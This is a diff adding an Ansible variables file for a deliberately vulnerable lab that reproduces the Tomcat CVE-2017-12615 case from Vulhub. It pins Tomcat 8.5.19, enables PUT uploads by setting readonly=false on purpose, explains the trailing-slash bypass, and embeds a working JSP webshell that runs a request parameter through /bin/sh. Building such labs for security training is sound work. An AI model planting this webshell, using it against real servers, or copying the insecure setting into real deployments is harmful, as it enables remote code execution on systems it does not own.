@@ -1,0 +1,53 @@
+---
+# Apache Tomcat version installed. Vulhub's tomcat/CVE-2017-12615 builds on
+# image vulhub/tomcat:8.5.19, so the native role installs the same 8.5.19
+# release from the Apache archive. The version is load-bearing: the "upload a
+# .jsp via PUT with a trailing slash" bypass was fixed in later 8.5.x lines, so
+# even with readonly=false a patched Tomcat will not write the JSP. The role
+# asserts on this version at deploy time (ADR 0001 version-pin rule).
+tomcat_version: "8.5.19"
+
+# Where Tomcat is unpacked and run from. Mirrors Vulhub's /usr/local/tomcat.
+tomcat_home: /usr/local/tomcat
+
+# Unprivileged account Tomcat runs as. The JSP webshell the attacker uploads
+# executes as this user, so the RCE proof lands as `tomcat`, not root.
+tomcat_user: tomcat
+
+# Apache archive keeps every historical Tomcat release. 8.5.19 is only in the
+# archive (not the live dist mirror), so pull it from archive.apache.org.
+tomcat_src_url: "https://archive.apache.org/dist/tomcat/tomcat-8/v{{ tomcat_version }}/bin/apache-tomcat-{{ tomcat_version }}.tar.gz"
+
+# Directory used to download/unpack the Tomcat tarball.
+src_dir: /usr/local/src
+
+# Port Tomcat's HTTP connector listens on (Vulhub maps container :8080 ->
+# host :8080; the stock server.xml already uses 8080).
+listen_port: 8080
+
+# The vulnerability itself: Vulhub sets readonly=false on the DefaultServlet in
+# conf/web.xml, which lets HTTP PUT write files into the web root. This is the
+# exact <init-param> block Vulhub's Dockerfile inserts before the DefaultServlet
+# <load-on-startup>1</load-on-startup> line. Remove it and PUT is refused (405),
+# so this is the knob that carries the vuln.
+readonly_init_param: "<init-param><param-name>readonly</param-name><param-value>false</param-value></init-param>"
+
+# Path the attacker PUTs the webshell to. The TRAILING SLASH is the CVE-2017-12615
+# bypass: Tomcat's DefaultServlet refuses to write a name ending in `.jsp`, but a
+# trailing `/` sidesteps the suffix check and the file lands on disk as `poc.jsp`,
+# which Jasper then compiles and executes on GET. Change the basename freely.
+webshell_name: "poc.jsp"
+
+# The JSP webshell body. A minimal command webshell: it runs the `cmd` request
+# parameter through /bin/sh and streams the output back. The exploit uploads this
+# via PUT, then GETs it with ?cmd=id. Success signal: `uid=`.
+webshell_jsp: >-
+  <%@ page import="java.io.*" %><%
+  String c = request.getParameter("cmd");
+  if (c != null) {
+    Process p = Runtime.getRuntime().exec(new String[]{"/bin/sh","-c",c});
+    BufferedReader br = new BufferedReader(new InputStreamReader(p.getInputStream()));
+    String l;
+    while ((l = br.readLine()) != null) { out.println(l); }
+  }
+  %>
